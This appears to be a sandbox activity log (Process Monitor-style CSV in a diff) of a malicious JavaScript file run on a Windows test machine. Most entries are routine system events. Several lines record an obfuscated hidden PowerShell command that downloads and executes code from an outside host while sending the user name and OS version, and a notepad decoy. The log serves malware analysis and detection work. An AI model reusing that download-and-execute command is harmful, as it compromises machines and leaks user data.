@@ -1,0 +1,313 @@
+7:08:22,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\ActivityDataModel\ReaderRevisionInfo\AEA4F06F-933F-C34B-8C6D-4BC68B48962B,  =  1㈱　笀 †䐢瑡扡獡䥥獮慴据䥥≤㨠㐠ㄹ㤰ਬ†∠敓畱湥散•›㜳ⰸ †愢瑣癩瑩卹潴敲摉•›䄢䅅䘴㘰ⵆ㌹䘳䌭㐳ⵂ䌸䐶㐭䍂㠶㑂㤸㈶≂ਬ†∠楦瑬牥•›੻†††椢剳慥䙤汩整≲㨠〠ਬ†††漢楲楧䙮汩整䭲祥•›ⰰ ††∠瑳瑡䙥汩整䭲祥•›ⰰ ††∠獵牥捁楴湯瑓瑡䙥汩整≲㨠〠 †੽੽
+7:08:22,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\ActivityDataModel\ReaderRevisionInfo\AEA4F06F-933F-C34B-8C6D-4BC68B48962B,  =  1㈱　笀 †䐢瑡扡獡䥥獮慴据䥥≤㨠㐠ㄹ㤰ਬ†∠敓畱湥散•›㠳ⰰ †愢瑣癩瑩卹潴敲摉•›䄢䅅䘴㘰ⵆ㌹䘳䌭㐳ⵂ䌸䐶㐭䍂㠶㑂㤸㈶≂ਬ†∠楦瑬牥•›੻†††椢剳慥䙤汩整≲㨠〠ਬ†††漢楲楧䙮汩整䭲祥•›ⰰ ††∠瑳瑡䙥汩整䭲祥•›ⰰ ††∠獵牥捁楴湯瑓瑡䙥汩整≲㨠〠 †੽੽
+7:08:23,Process,CreateProcess,services.exe,664,C:\Windows\System32\svchost.exe -k LocalSystemNetworkRestricted -p -s WdiSystemHost,2592
+7:08:23,File,CreateFile,svchost.exe,1140,C:\Windows\System32\winevt\Logs\Microsoft-Windows-Program-Compatibility-Assistant%4CompatAfterUpgrade.evtx,N/A
+7:08:23,Registry,RegSetValue,svchost.exe,800,HKLM\System\CurrentControlSet\Services\bam\State\UserSettings\S-1-5-21-747391862-3244794023-231862274-1000\\Device\HarddiskVolume1\Windows\System32\dllhost.exe,  =  D7 7A E8 53 9F 40 D9 01 00 00 00 00 00 00 00 00
+7:08:23,Process,CreateProcess,svchost.exe,800,C:\Windows\system32\DllHost.exe /Processid:{AB8902B4-09CA-4BB6-B78D-A8F59079A8D5},916
+7:08:23,File,CreateFile,Explorer.EXE,4660,C:\Users\besto\AppData\Roaming\Microsoft\SystemCertificates\My\AppContainerUserCertRead,d41d8cd98f00b204e9800998ecf8427e,,
+7:08:23,File,CreateFile,Explorer.EXE,4660,C:\Users\besto\AppData\Roaming\Microsoft\SystemCertificates\My\AppContainerUserCertRead,d41d8cd98f00b204e9800998ecf8427e,,
+7:08:23,File,CreateFile,Explorer.EXE,4660,C:\Users\besto\AppData\Roaming\Microsoft\SystemCertificates\My\AppContainerUserCertRead,d41d8cd98f00b204e9800998ecf8427e,,
+7:08:24,File,CreateFile,Explorer.EXE,4660,C:\Users\besto\AppData\Roaming\Microsoft\SystemCertificates\My\AppContainerUserCertRead,d41d8cd98f00b204e9800998ecf8427e,,
+7:08:24,File,CreateFile,Explorer.EXE,4660,C:\Users\besto\AppData\Roaming\Microsoft\SystemCertificates\My\AppContainerUserCertRead,d41d8cd98f00b204e9800998ecf8427e,,
+7:08:24,File,CreateFile,Explorer.EXE,4660,C:\Users\besto\AppData\Roaming\Microsoft\SystemCertificates\My\AppContainerUserCertRead,d41d8cd98f00b204e9800998ecf8427e,,
+7:08:24,Registry,RegSetValue,MsMpEng.exe,2952,HKLM\SOFTWARE\Microsoft\Windows Defender\Reporting\SigUpdateTimestampsSinceLastHB,  =  
+7:08:24,File,CreateFolder,Explorer.EXE,4660,C:\Users\besto\Desktop
+7:08:24,File,CreateFolder,Explorer.EXE,4660,C:\Users\besto\Desktop
+7:08:24,File,CreateFolder,Explorer.EXE,4660,C:\Users\besto\Desktop\Tools
+7:08:24,File,CreateFolder,Explorer.EXE,4660,C:\Users\besto\Desktop\Tools
+7:08:24,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\ActivityDataModel\ReaderRevisionInfo\AEA4F06F-933F-C34B-8C6D-4BC68B48962B,  =  1㈱　笀 †䐢瑡扡獡䥥獮慴据䥥≤㨠㐠ㄹ㤰ਬ†∠敓畱湥散•›㠳ⰱ †愢瑣癩瑩卹潴敲摉•›䄢䅅䘴㘰ⵆ㌹䘳䌭㐳ⵂ䌸䐶㐭䍂㠶㑂㤸㈶≂ਬ†∠楦瑬牥•›੻†††椢剳慥䙤汩整≲㨠〠ਬ†††漢楲楧䙮汩整䭲祥•›ⰰ ††∠瑳瑡䙥汩整䭲祥•›ⰰ ††∠獵牥捁楴湯瑓瑡䙥汩整≲㨠〠 †੽੽
+7:08:24,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\ActivityDataModel\ReaderRevisionInfo\AEA4F06F-933F-C34B-8C6D-4BC68B48962B,  =  1㈱　笀 †䐢瑡扡獡䥥獮慴据䥥≤㨠㐠ㄹ㤰ਬ†∠敓畱湥散•›㠳ⰳ †愢瑣癩瑩卹潴敲摉•›䄢䅅䘴㘰ⵆ㌹䘳䌭㐳ⵂ䌸䐶㐭䍂㠶㑂㤸㈶≂ਬ†∠楦瑬牥•›੻†††椢剳慥䙤汩整≲㨠〠ਬ†††漢楲楧䙮汩整䭲祥•›ⰰ ††∠瑳瑡䙥汩整䭲祥•›ⰰ ††∠獵牥捁楴湯瑓瑡䙥汩整≲㨠〠 †੽੽
+7:08:24,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\wbemcomn.dll,cc5b39d4d84945f4f12a35f56bdd32ea,,
+7:08:24,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\wbem\wbemprox.dll,455c1dbbb4d895a65e3b422473d46684,,
+7:08:24,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\wbem\wbemsvc.dll,aee2a482c5535ecb6e942a7e47a6b51e,,
+7:08:24,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\wbem\fastprox.dll,3a1a5efa7d0c56dc75e1680002894936,,
+7:08:24,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\amsi.dll,335571fc8936677dc1942bfd2e14a8cf,,
+7:08:24,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\userenv.dll,6331627f363f17f1b1d28c4fe3fb433b,,
+7:08:24,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\profapi.dll,4a7468ff74f0114626b2f7d1dd5d9fc7,,
+7:08:24,File,CreateFile,procmon64.exe,6912,C:\Program Files\Windows Defender\MpOAV.dll,719287bbba500d778675c4107412bd98,,
+7:08:25,Network,TCP Send,OneDriveStandaloneUpdater.exe,7596,192.168.51.1:443
+7:08:25,Network,TCP Receive,OneDriveStandaloneUpdater.exe,7596
+7:08:25,Network,TCP Send,OneDriveStandaloneUpdater.exe,7596,192.168.51.1:80
+7:08:25,Network,TCP Receive,OneDriveStandaloneUpdater.exe,7596
+7:08:25,File,CreateFolder,OneDriveStandaloneUpdater.exe,7596,C:\Users\besto\AppData\LocalLow\Microsoft\CryptnetUrlCache\MetaData
+7:08:25,File,CreateFile,OneDriveStandaloneUpdater.exe,7596,C:\Users\besto\AppData\LocalLow\Microsoft\CryptnetUrlCache\MetaData\57C8EDB95DF3F0AD4EE2DC2B8CFD4157,6a0f81b64918a05b44562f6022fd05fc,,
+7:08:25,File,CreateFolder,OneDriveStandaloneUpdater.exe,7596,C:\Users\besto\AppData\LocalLow\Microsoft\CryptnetUrlCache\Content
+7:08:25,File,CreateFile,OneDriveStandaloneUpdater.exe,7596,C:\Users\besto\AppData\LocalLow\Microsoft\CryptnetUrlCache\Content\57C8EDB95DF3F0AD4EE2DC2B8CFD4157,be5eae9bd85769bce02d6e52a4927bcd,,
+7:08:26,Registry,RegSetValue,ctfmon.exe,4464,HKCU\SOFTWARE\Microsoft\Input\TypingInsights\Insights,  =  02 00 00 00 07 1D E8 C1 31 CC 83 60 A3 D6 D9 C1
+7:08:26,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\ActivityDataModel\ReaderRevisionInfo\AEA4F06F-933F-C34B-8C6D-4BC68B48962B,  =  1㈱　笀 †䐢瑡扡獡䥥獮慴据䥥≤㨠㐠ㄹ㤰ਬ†∠敓畱湥散•›㠳ⰴ †愢瑣癩瑩卹潴敲摉•›䄢䅅䘴㘰ⵆ㌹䘳䌭㐳ⵂ䌸䐶㐭䍂㠶㑂㤸㈶≂ਬ†∠楦瑬牥•›੻†††椢剳慥䙤汩整≲㨠〠ਬ†††漢楲楧䙮汩整䭲祥•›ⰰ ††∠瑳瑡䙥汩整䭲祥•›ⰰ ††∠獵牥捁楴湯瑓瑡䙥汩整≲㨠〠 †੽੽
+7:08:26,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\ActivityDataModel\ReaderRevisionInfo\AEA4F06F-933F-C34B-8C6D-4BC68B48962B,  =  1㈱　笀 †䐢瑡扡獡䥥獮慴据䥥≤㨠㐠ㄹ㤰ਬ†∠敓畱湥散•›㠳ⰶ †愢瑣癩瑩卹潴敲摉•›䄢䅅䘴㘰ⵆ㌹䘳䌭㐳ⵂ䌸䐶㐭䍂㠶㑂㤸㈶≂ਬ†∠楦瑬牥•›੻†††椢剳慥䙤汩整≲㨠〠ਬ†††漢楲楧䙮汩整䭲祥•›ⰰ ††∠瑳瑡䙥汩整䭲祥•›ⰰ ††∠獵牥捁楴湯瑓瑡䙥汩整≲㨠〠 †੽੽
+7:08:26,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\mswsock.dll,89ca286e36756dd0dde53acd953f44dc,,
+7:08:26,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\dnsapi.dll,c34ba7e91b599463da4e7b6fa5207be7,,
+7:08:26,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\IPHLPAPI.DLL,86018413edd46079d6ff4763b52185fc,,
+7:08:26,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\nsi.dll,3bacc52f844ea1b30b8ef8ba0d08bf0d,,
+7:08:26,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\NapiNSP.dll,5cffcd8657bd679a9a27b724f00aea3a,,
+7:08:26,Network,UDP Send,svchost.exe,2252,192.168.51.1:53
+7:08:26,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\pnrpnsp.dll,f5141d957403b35702947066051cb944,,
+7:08:26,Network,UDP Receive,svchost.exe,2252
+7:08:26,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\wshbth.dll,5d45b3c64d79c5120f4c48b4d77cf99d,,
+7:08:26,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\nlaapi.dll,ce312d122d84520c6520a015b7709f7c,,
+7:08:26,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\winrnr.dll,11b768c4a439a4d895f511836c18f3c5,,
+7:08:26,File,CreateFile,procmon64.exe,6912,C:\Windows\System32\rasadhlp.dll,1fa4c02be0e529389c1c7243c3a23b34,,
+7:08:27,File,CreateFile,taskhostw.exe,4244,C:\Users\besto\AppData\Local\Microsoft\Windows\WebCache\V01.chk,f0bf0b054522b889e6a1797945f07a26,,
+7:08:27,File,CreateFile,taskhostw.exe,4244,C:\Users\besto\AppData\Local\Microsoft\Windows\WebCache\V01tmp.log,N/A
+7:08:27,File,CreateFolder,taskhostw.exe,4244,C:\Users\besto\AppData\Local\Microsoft\Windows\WebCache
+7:08:27,File,RenameFile,taskhostw.exe,4244,C:\Users\besto\AppData\Local\Microsoft\Windows\WebCache\V01.log,C:\Users\besto\AppData\Local\Microsoft\Windows\WebCache\V0100006.log
+7:08:27,File,CreateFolder,taskhostw.exe,4244,C:\Users\besto\AppData\Local\Microsoft\Windows\WebCache
+7:08:27,File,RenameFile,taskhostw.exe,4244,C:\Users\besto\AppData\Local\Microsoft\Windows\WebCache\V01tmp.log,C:\Users\besto\AppData\Local\Microsoft\Windows\WebCache\V01.log
+7:08:27,File,CreateFolder,taskhostw.exe,4244,C:\Users\besto\AppData\Local\Microsoft\Windows\WebCache
+7:08:27,File,RenameFile,taskhostw.exe,4244,C:\Users\besto\AppData\Local\Microsoft\Windows\WebCache\V0100005.log,C:\Users\besto\AppData\Local\Microsoft\Windows\WebCache\V01tmp.log
+7:08:27,File,CreateFile,taskhostw.exe,4244,C:\Users\besto\AppData\Local\Microsoft\Windows\WebCache\V01tmp.log,N/A
+7:08:29,File,CreateFolder,Explorer.EXE,4660,C:\Users\besto\Desktop
+7:08:29,File,CreateFolder,Explorer.EXE,4660,C:\Users\besto\Desktop
+7:08:29,Process,CreateProcess,Explorer.EXE,4660,C:\Windows\System32\WScript.exe C:\Users\besto\Desktop\Malware\dc612f5c0b115b5a13bdb9e86f89c5bfe232e5eb76a07c3c0a6d949f80af89fd.js ,7440
+7:08:29,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\FileExts\.js\OpenWithList\MRUList,  =  abc
+7:08:29,File,CreateFile,Explorer.EXE,4660,C:\Users\besto\AppData\Roaming\Microsoft\Windows\Recent\AutomaticDestinations\9f5c7755804b850a.automaticDestinations-ms,f6143a4f95eea006cd5d436b90fb813c,,
+7:08:29,File,CreateFile,Explorer.EXE,4660,C:\Users\besto\AppData\Roaming\Microsoft\Windows\Recent\AutomaticDestinations\f01b4d95cf55d32a.automaticDestinations-ms,6c6e9c86839db9a18f561e33fd131f8a,,
+7:08:29,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Search\JumplistData\{1AC14E77-02E7-4E5D-B744-2EB1AE5198B7}\WScript.exe,  =  
+7:08:29,Registry,RegSetValue,DllHost.exe,916,HKLM\System\CurrentControlSet\Services\bam\State\UserSettings\S-1-5-21-747391862-3244794023-231862274-1000\\Device\HarddiskVolume1\Windows\System32\dllhost.exe,  =  2F ED 80 57 9F 40 D9 01 00 00 00 00 00 00 00 00
+7:08:29,File,CreateFile,Explorer.EXE,4660,C:\Users\besto\AppData\Roaming\Microsoft\Windows\Recent\dc612f5c0b115b5a13bdb9e86f89c5bfe232e5eb76a07c3c0a6d949f80af89fd.lnk,bfb926d8addd7a285f7ec4c45de03bc0,,
+7:08:29,File,CreateFile,Explorer.EXE,4660,C:\Users\besto\AppData\Roaming\Microsoft\Windows\Recent\AutomaticDestinations\5f7b5f1e01b83767.automaticDestinations-ms,f5a5f099f44c78f482b3ff883c4a846a,,
+7:08:29,File,CreateFile,Explorer.EXE,4660,C:\Users\besto\AppData\Roaming\Microsoft\Windows\Recent\Malware.lnk,a9e8f2739c35f45df05a718370d70ee7,,
+7:08:29,File,CreateFolder,WScript.exe,7440,C:\Users\besto\AppData\Local\Microsoft\Windows\Caches
+7:08:29,File,CreateFolder,WScript.exe,7440,C:\Users\besto\AppData\Local\Microsoft\Windows\Caches
+7:08:29,Registry,RegSetValue,WScript.exe,7440,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\ZoneMap\ProxyBypass,  =  1
+7:08:29,Registry,RegSetValue,WScript.exe,7440,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\ZoneMap\IntranetName,  =  1
+7:08:29,Registry,RegSetValue,WScript.exe,7440,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\ZoneMap\UNCAsIntranet,  =  1
+7:08:29,Registry,RegSetValue,WScript.exe,7440,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\ZoneMap\AutoDetect,  =  0
+7:08:29,Registry,RegSetValue,WScript.exe,7440,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\ZoneMap\ProxyBypass,  =  1
+7:08:29,Registry,RegSetValue,WScript.exe,7440,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\ZoneMap\IntranetName,  =  1
+7:08:29,Registry,RegSetValue,WScript.exe,7440,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\ZoneMap\UNCAsIntranet,  =  1
+7:08:29,Registry,RegSetValue,WScript.exe,7440,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Internet Settings\ZoneMap\AutoDetect,  =  0
+7:08:29,Registry,RegSetValue,WScript.exe,7440,HKLM\System\CurrentControlSet\Services\bam\State\UserSettings\S-1-5-21-747391862-3244794023-231862274-1000\\Device\HarddiskVolume1\Windows\System32\cmd.exe,  =  E3 9B BB 57 9F 40 D9 01 00 00 00 00 00 00 00 00
+7:08:29,Process,CreateProcess,WScript.exe,7440,C:\Windows\System32\cmd.exe /c start /b notepad C:\Users\besto\Desktop\Malware\dc612f5c0b115b5a13bdb9e86f89c5bfe232e5eb76a07c3c0a6d949f80af89fd.js & powershell -w hidden IE`x(Ne`w-Obj`ect Net.WebC`lient).DownLoadString('http://t.z'+'z3r0.com/7p.php?0.7*mail_js*besto*MRHOST*'+[Environment]::OSVersion.version.Major);bpu ('http://t.z'+'z3r0.com/mail.jsp?js_0.7'),3144
+7:08:30,Registry,RegSetValue,cmd.exe,3144,HKLM\System\CurrentControlSet\Services\bam\State\UserSettings\S-1-5-21-747391862-3244794023-231862274-1000\\Device\HarddiskVolume1\Windows\System32\conhost.exe,  =  C3 77 C2 57 9F 40 D9 01 00 00 00 00 00 00 00 00
+7:08:30,Process,CreateProcess,cmd.exe,3144,\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1,704
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\UploadMonthlyInternetBytes,  =  
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\UploadMonthlyLanBytes,  =  
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyInternetBytes,  =  
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyLanBytes,  =  
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyLinkLocalBytes,  =  
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyCdnBytes,  =  
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyCacheHostBytes,  =  
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyGroupBytes,  =  
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateFrBps,  =  
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateBkBps,  =  
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateFrCnt,  =  0
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\DownloadMonthlyRateBkCnt,  =  1
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Usage\MonthID,  =  2
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DownloadMode_BackCompat,  =  1
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DODownloadMode,  =  1
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DownloadMode_BackCompat,  =  1
+7:08:30,Registry,RegSetValue,svchost.exe,8104,HKU\S-1-5-20\SOFTWARE\Microsoft\Windows\CurrentVersion\DeliveryOptimization\Config\DODownloadMode,  =  1
+7:08:30,Registry,RegSetValue,cmd.exe,3144,HKLM\System\CurrentControlSet\Services\bam\State\UserSettings\S-1-5-21-747391862-3244794023-231862274-1000\\Device\HarddiskVolume1\Windows\System32\notepad.exe,  =  68 DD 13 58 9F 40 D9 01 00 00 00 00 00 00 00 00
+7:08:30,Process,CreateProcess,cmd.exe,3144,notepad  C:\Users\besto\Desktop\Malware\dc612f5c0b115b5a13bdb9e86f89c5bfe232e5eb76a07c3c0a6d949f80af89fd.js ,1536
+7:08:30,Registry,RegSetValue,cmd.exe,3144,HKLM\System\CurrentControlSet\Services\bam\State\UserSettings\S-1-5-21-747391862-3244794023-231862274-1000\\Device\HarddiskVolume1\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,  =  94 6B 18 58 9F 40 D9 01 00 00 00 00 00 00 00 00
+7:08:30,Process,CreateProcess,cmd.exe,3144,powershell  -w hidden IE`x(Ne`w-Obj`ect Net.WebC`lient).DownLoadString('http://t.z'+'z3r0.com/7p.php?0.7*mail_js*besto*MRHOST*'+[Environment]::OSVersion.version.Major);bpu ('http://t.z'+'z3r0.com/mail.jsp?js_0.7'),2136
+7:08:30,Registry,RegSetValue,System,4,HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\AppCompatFlags\CIT\Module\Microsoft.NET/Framework64/v4.0.30319/clr.dll\\Device\HarddiskVolume1\Windows\System32\WindowsPowerShell\v1.0\powershell.exe,  =  
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\CatRoot
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\catroot2
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\CatRoot
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\catroot2
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\CatRoot
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\catroot2
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\CatRoot
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\catroot2
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\CatRoot
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\catroot2
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\CatRoot
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\catroot2
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\CatRoot
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\catroot2
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\CatRoot
+7:08:31,Registry,RegSetValue,System,4,HKLM\System\CurrentControlSet\Services\bam\State\UserSettings\S-1-5-21-747391862-3244794023-231862274-1000\\Device\HarddiskVolume1\Windows\System32\notepad.exe,  =  58 FB B0 58 9F 40 D9 01 00 00 00 00 00 00 00 00
+7:08:31,Registry,RegSetValue,System,4,HKLM\System\CurrentControlSet\Services\bam\State\UserSettings\S-1-5-21-747391862-3244794023-231862274-1000\SequenceNumber,  =  20
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\catroot2
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\CatRoot
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\catroot2
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\CatRoot
+7:08:31,File,CreateFolder,MsMpEng.exe,2952,C:\Windows\System32\catroot2
+7:08:31,Registry,RegSetValue,MsMpEng.exe,2952,HKLM\SOFTWARE\Microsoft\Windows Defender\Reporting\SigUpdateTimestampsSinceLastHB,  =  
+7:08:31,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\ActivityDataModel\ReaderRevisionInfo\AEA4F06F-933F-C34B-8C6D-4BC68B48962B,  =  1㈱　笀 †䐢瑡扡獡䥥獮慴据䥥≤㨠㐠ㄹ㤰ਬ†∠敓畱湥散•›㠳ⰷ †愢瑣癩瑩卹潴敲摉•›䄢䅅䘴㘰ⵆ㌹䘳䌭㐳ⵂ䌸䐶㐭䍂㠶㑂㤸㈶≂ਬ†∠楦瑬牥•›੻†††椢剳慥䙤汩整≲㨠〠ਬ†††漢楲楧䙮汩整䭲祥•›ⰰ ††∠瑳瑡䙥汩整䭲祥•›ⰰ ††∠獵牥捁楴湯瑓瑡䙥汩整≲㨠〠 †੽੽
+7:08:31,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\ActivityDataModel\ReaderRevisionInfo\AEA4F06F-933F-C34B-8C6D-4BC68B48962B,  =  1㈱　笀 †䐢瑡扡獡䥥獮慴据䥥≤㨠㐠ㄹ㤰ਬ†∠敓畱湥散•›㠳ⰹ †愢瑣癩瑩卹潴敲摉•›䄢䅅䘴㘰ⵆ㌹䘳䌭㐳ⵂ䌸䐶㐭䍂㠶㑂㤸㈶≂ਬ†∠楦瑬牥•›੻†††椢剳慥䙤汩整≲㨠〠ਬ†††漢楲楧䙮汩整䭲祥•›ⰰ ††∠瑳瑡䙥汩整䭲祥•›ⰰ ††∠獵牥捁楴湯瑓瑡䙥汩整≲㨠〠 †੽੽
+7:08:31,Registry,RegSetValue,ctfmon.exe,4464,HKCU\SOFTWARE\Microsoft\Input\TypingInsights\Insights,  =  02 00 00 00 07 1D E8 C1 31 CC 83 60 A3 D6 D9 C1
+7:08:31,File,CreateFolder,notepad.exe,1536,C:\Users\besto\AppData\Local\Microsoft\Windows\Caches
+7:08:31,File,CreateFolder,notepad.exe,1536,C:\Users\besto\AppData\Local\Microsoft\Windows\Caches
+7:08:31,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\FileExts\.js\OpenWithList\MRUList,  =  bac
+7:08:31,Registry,RegSetValue,ctfmon.exe,4464,HKCU\SOFTWARE\Microsoft\Input\TypingInsights\Insights,  =  02 00 00 00 07 1D E8 C1 31 CC 83 60 A3 D6 D9 C1
+7:08:31,File,CreateFile,Explorer.EXE,4660,C:\Users\besto\AppData\Roaming\Microsoft\Windows\Recent\AutomaticDestinations\9b9cdc69c1c24e2b.automaticDestinations-ms,3ef579f695eae7c338b8d3baf6f243a4,,
+7:08:31,Registry,RegSetValue,Explorer.EXE,4660,HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Search\JumplistData\{1AC14E77-02E7-4E5D-B744-2EB1AE5198B7}\notepad.exe,  =  
+7:08:31,File,CreateFile,Explorer.EXE,4660,C:\Users\besto\AppData\Roaming\Microsoft\Windows\Recent\AutomaticDestinations\f01b4d95cf55d32a.automaticDestinations-ms,6c6e9c86839db9a18f561e33fd131f8a,,
+7:08:32,Registry,RegSetValue,MsMpEng.exe,2952,HKLM\SOFTWARE\Microsoft\Windows Defender\Reporting\SigUpdateTimestampsSinceLastHB,  =  
+7:08:32,Registry,RegSetValue,MsMpEng.exe,2952,HKLM\SOFTWARE\Microsoft\Windows Defender\Reporting\SigUpdateTimestampsSinceLastHB,  =  
+7:08:32,Registry,RegSetValue,MsMpEng.exe,2952,HKLM\SOFTWARE\Microsoft\Windows Defender\Reporting\SigUpdateTimestampsSinceLastHB,  =  
+7:08:32,File,CreateFile,powershell.exe,2136,C:\Users\besto\AppData\Local\Temp\__PSScriptPolicyTest_bhv4f1mv.as2.ps1,N/A
+7:08:32,File,CreateFile,powershell.exe,2136,C:\Users\besto\AppData\Local\Temp\__PSScriptPolicyTest_p40sqkfq.g0d.psm1,N/A
+7:08:32,File,CreateFolder,powershell.exe,2136,C:\Windows\System32\CatRoot
+7:08:32,File,CreateFolder,powershell.exe,2136,C:\Windows\System32\catroot2
